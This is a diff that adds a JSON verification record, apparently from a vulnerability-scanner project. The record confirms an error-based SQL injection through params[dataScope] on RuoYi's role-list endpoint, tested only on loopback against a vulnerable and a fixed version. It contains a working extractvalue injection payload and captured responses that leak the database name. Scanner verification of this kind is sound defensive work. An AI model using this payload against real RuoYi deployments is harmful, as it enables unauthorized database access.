@@ -1,0 +1,110 @@
+{
+  "schema": 1,
+  "cve": "N/A",
+  "draft_id": "ruoyi_role_datascope_sqli",
+  "template": "error_sqli",
+  "plugin_sha256": "56630aa08c9b36fa82b28f0b84ca1a8304ae47f32eb1dc3abce4da7947b2b92c",
+  "captured_at": "2026-12-27T09:42:36.198200+00:00",
+  "target_scope": "loopback_only",
+  "verify_method": "真实 RuoYi v4.6.0（params[dataScope] 注入漏洞版）vs v4.8.0（含 clearDataScope 修复）",
+  "evidence_role": "real_response",
+  "verified": true,
+  "tier": "C_real_bidirectional",
+  "limitations": [
+    "仅本地回环地址验证（127.0.0.1），未访问任何外部目标",
+    "使用本地独立 MySQL 测试库与探测账号；为使自动化登录可复现，登录链使用项目自带验证码 OCR",
+    "真实响应抓包仅保存状态码/关键标记/脱敏摘要与 body 哈希，不保存完整会话 Cookie 与账号口令"
+  ],
+  "vulnerable": {
+    "version": "4.6.0",
+    "source": "RuoYi 官方标签 v4.6.0（源码编译，JDK8 + 独立 MySQL，DataScopeAspect 未清空 params[dataScope]）",
+    "target": "http://127.0.0.1:18122/",
+    "expected": "CONFIRMED",
+    "http_capture": {
+      "target": "http://127.0.0.1:18122/",
+      "captured_at": "2026-12-27T09:42:36.217326+00:00",
+      "account": "admin",
+      "direct_status": "CONFIRMED",
+      "direct_evidence": "注入请求响应出现 SQL 报错特征，基线响应未出现",
+      "responses": {
+        "control": {
+          "path": "/system/role/list",
+          "payload": "",
+          "markers_found": [],
+          "http_status": 200,
+          "content_type": "application/json",
+          "body_sha256": "cc05e9cd8224efc674790413aa34093158e2e26a93f1cc43a2e7e27ab72de426",
+          "body_excerpt": "{\"total\":2,\"rows\":[{\"searchValue\":null,\"createBy\":null,\"createTime\":\"2026-12-27 17:39:06\",\"updateBy\":null,\"updateTime\":null,\"remark\":\"超级管理员\",\"params\":{},\"roleId\":1,\"roleName\":\"超级管理员\",\"roleKey\":\"admin\",\"roleSort\":\"1\",\"dataScope\":\"1\",\"status\":\"0\",\"delFlag\":\"0\",\"flag\":false,\"menuIds\":null,\"deptIds\":nul"
+        },
+        "inject": {
+          "path": "/system/role/list",
+          "payload": "and extractvalue(1,concat(0x7e,(select database()),0x7e))",
+          "markers_found": [
+            "XPATH syntax error",
+            "Error querying database"
+          ],
+          "http_status": 200,
+          "content_type": "application/json",
+          "body_sha256": "2d1eab067d37fe795939dc7f579c4ae4f250c0e165e03eec4694be20760c0112",
+          "body_excerpt": "{\"msg\":\"运行时异常:\\r\\n### Error querying database.  Cause: java.sql.SQLException: XPATH syntax error: '~ry_factory_460~'\\r\\n### The error may exist in URL [jar:file:/D:/HZR_PROJECTS/ruoyi-scan/.worktrees/feat-auto-20261226-bdb2d595/lab/version_matrix/src/v4.6.0/ruoyi-admin/target/ruoyi-admin.jar!/BOOT-INF/lib/ruoyi-sys"
+        }
+      },
+      "login": {
+        "ok": true,
+        "reason": "ok",
+        "auth_base": "",
+        "auth_login_url": "http://127.0.0.1:18122/login"
+      }
+    },
+    "plugin_status": "CONFIRMED",
+    "plugin_evidence": "探测账号 admin 的 dataScope 报错注入响应出现 SQL 报错特征，基线响应未出现",
+    "plugin_unknown_reason": "",
+    "plugin_error": "",
+    "plugin_blocked_events": []
+  },
+  "fixed": {
+    "version": "4.8.0",
+    "source": "RuoYi 官方标签 v4.8.0（含官方修复提交 e1cab589f2 的 clearDataScope）",
+    "target": "http://127.0.0.1:18102/",
+    "expected": "SAFE",
+    "http_capture": {
+      "target": "http://127.0.0.1:18102/",
+      "captured_at": "2026-12-27T09:42:38.474065+00:00",
+      "account": "admin",
+      "direct_status": "SAFE",
+      "direct_evidence": "注入请求返回正常列表 JSON，未出现 SQL 报错特征",
+      "responses": {
+        "control": {
+          "path": "/system/role/list",
+          "payload": "",
+          "markers_found": [],
+          "http_status": 200,
+          "content_type": "application/json",
+          "body_sha256": "3e8f7e98626c5f64878e1e6b800016b74b03d20c92ac4c05ae419fe344a27c5c",
+          "body_excerpt": "{\"total\":3,\"rows\":[{\"createBy\":null,\"createTime\":\"2026-12-26 23:16:44\",\"updateBy\":null,\"updateTime\":null,\"remark\":\"超级管理员\",\"roleId\":1,\"roleName\":\"超级管理员\",\"roleKey\":\"admin\",\"roleSort\":\"1\",\"dataScope\":\"1\",\"status\":\"0\",\"delFlag\":\"0\",\"flag\":false,\"menuIds\":null,\"deptIds\":null,\"permissions\":null,\"admin\":tr"
+        },
+        "inject": {
+          "path": "/system/role/list",
+          "payload": "and extractvalue(1,concat(0x7e,(select database()),0x7e))",
+          "markers_found": [],
+          "http_status": 200,
+          "content_type": "application/json",
+          "body_sha256": "3e8f7e98626c5f64878e1e6b800016b74b03d20c92ac4c05ae419fe344a27c5c",
+          "body_excerpt": "{\"total\":3,\"rows\":[{\"createBy\":null,\"createTime\":\"2026-12-26 23:16:44\",\"updateBy\":null,\"updateTime\":null,\"remark\":\"超级管理员\",\"roleId\":1,\"roleName\":\"超级管理员\",\"roleKey\":\"admin\",\"roleSort\":\"1\",\"dataScope\":\"1\",\"status\":\"0\",\"delFlag\":\"0\",\"flag\":false,\"menuIds\":null,\"deptIds\":null,\"permissions\":null,\"admin\":true},{\"createBy\":null,\"createTime\":\"2026-12-26 23:16:44\",\"updateBy\":null,\"updateTime\":null,\"remark\":\"普通角色\",\"roleId\":2,\"roleName\":\"普通角色\",\"role"
+        }
+      },
+      "login": {
+        "ok": true,
+        "reason": "ok",
+        "auth_base": "",
+        "auth_login_url": "http://127.0.0.1:18102/login"
+      }
+    },
+    "plugin_status": "SAFE",
+    "plugin_evidence": "探测账号 admin 注入请求返回正常列表 JSON，未出现 SQL 报错特征",
+    "plugin_unknown_reason": "",
+    "plugin_error": "",
+    "plugin_blocked_events": []
+  },
+  "verification_level": "real_target_verified"
+}
